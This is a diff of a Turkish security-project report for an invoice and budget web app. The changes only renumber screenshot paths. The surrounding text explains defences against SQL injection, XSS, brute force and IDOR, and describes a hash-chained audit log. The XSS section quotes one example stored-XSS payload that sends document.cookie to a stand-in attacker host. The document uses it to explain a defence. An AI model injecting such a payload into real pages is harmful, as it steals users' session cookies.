@@ -192,7 +192,7 @@ Invoice.query.filter(Invoice.provider.ilike(f"%{arama}%"))   # f-string burada S
 ### G8 — XSS ve CSP
 **Saldırı (stored XSS):** Saldırgan fatura notuna `<script>fetch('https://kotu.site?c='+document.cookie)</script>` yazar. Sayfa bunu HTML olarak basarsa, sayfayı açan herkesin tarayıcısında çalışır.
 
-**Önlem 1 — kaçışlama:** Jinja2 kullanıcı verisindeki `<` → `&lt;`, `>` → `&gt;` yapar; tarayıcı metni gösterir ama çalıştırmaz. Projede `|safe` filtresi hiç kullanılmadı (test bunu kontrol eder). Ekran görüntüsü: `docs/ekran_goruntuleri/08_xss_kacislandi.png`.
+**Önlem 1 — kaçışlama:** Jinja2 kullanıcı verisindeki `<` → `&lt;`, `>` → `&gt;` yapar; tarayıcı metni gösterir ama çalıştırmaz. Projede `|safe` filtresi hiç kullanılmadı (test bunu kontrol eder). Ekran görüntüsü: `docs/ekran_goruntuleri/10_xss_kacislama.png`.
 
 **Önlem 2 — CSP (Content Security Policy):** Sunucu tarayıcıya "bu sayfada yalnızca kendi alan adımdaki script dosyaları çalışabilir" der:
 ```
@@ -245,7 +245,7 @@ kayıt1: prev = 000...0    hash1 = SHA256(prev + içerik1)
 kayıt2: prev = hash1      hash2 = SHA256(hash1 + içerik2)
 kayıt3: prev = hash2      hash3 = SHA256(hash2 + içerik3)
 ```
-Biri kayıt2'nin içeriğini değiştirirse, yeniden hesaplanan hash2 kayıtlı değerle tutmaz. Kayıt2'yi silerse kayıt3'ün `prev` değeri kayıt1'in hash'iyle tutmaz. Admin **"Bütünlüğü doğrula"** düğmesine bastığında `verify_chain()` zinciri baştan sona yeniden hesaplar ve **ilk bozuk kaydı** gösterir (`docs/ekran_goruntuleri/22_denetim_kaydi_bozuk.png`). Sınırı için Bölüm 6.3'e bakın.
+Biri kayıt2'nin içeriğini değiştirirse, yeniden hesaplanan hash2 kayıtlı değerle tutmaz. Kayıt2'yi silerse kayıt3'ün `prev` değeri kayıt1'in hash'iyle tutmaz. Admin **"Bütünlüğü doğrula"** düğmesine bastığında `verify_chain()` zinciri baştan sona yeniden hesaplar ve **ilk bozuk kaydı** gösterir (`docs/ekran_goruntuleri/31_admin_denetim_kaydi_bozuk.png`). Sınırı için Bölüm 6.3'e bakın.
 
 **Testler:** `test_audit_chain_detects_tampering`, `test_audit_chain_detects_deletion`, `test_admin_verify_button`.
 
@@ -558,9 +558,9 @@ Hazırlık: Demodan önce uygulamayı açın, iki tarayıcı penceresi hazırlay
 3. **Anormal fatura (30 sn):** Faturalar → Elektrik, sağlayıcı "Marmara Enerji Perakende A.Ş." (aynı yazımla), tutar **3.500 TL** (bu sağlayıcının normal faturası ~700–1.100 TL) → R5 uyarısı ("medyanın ~3,9 katı").
 4. **Brute-force (60 sn):** Gizli pencerede `demo2` kullanıcısına 5 kez yanlış parola → 6. denemede **doğru parola** (`Butce!Plan2026`) girin → yine giremiyor (kilit). Ardından admin ile giriş → Yönetim → **Güvenlik izleme**: kilitli hesap ve başarısız denemeler; **Uyarılar**: brute-force uyarısı. Admin kilidi açabilir.
 5. **IDOR (20 sn):** `demo` girişliyken adres çubuğunda `/invoices/1` → 404.
-6. **Hash zinciri (30 sn):** Yönetim → Denetim kaydı → **Bütünlüğü doğrula** → "zincir sağlam". (Bozulmuş hâli için hazır ekran görüntüsü: `docs/ekran_goruntuleri/22_denetim_kaydi_bozuk.png`.)
+6. **Hash zinciri (30 sn):** Yönetim → Denetim kaydı → **Bütünlüğü doğrula** → "zincir sağlam". (Bozulmuş hâli için hazır ekran görüntüsü: `docs/ekran_goruntuleri/31_admin_denetim_kaydi_bozuk.png`.)
 
-**Yedek plan:** Canlı demo bozulursa `docs/ekran_goruntuleri/` içindeki 23 görüntü aynı akışı gösterir; sunum dosyasına koyun.
+**Yedek plan:** Canlı demo bozulursa `docs/ekran_goruntuleri/` içindeki 33 görüntü aynı akışı gösterir; sunum dosyasına koyun.
 
 ---
 
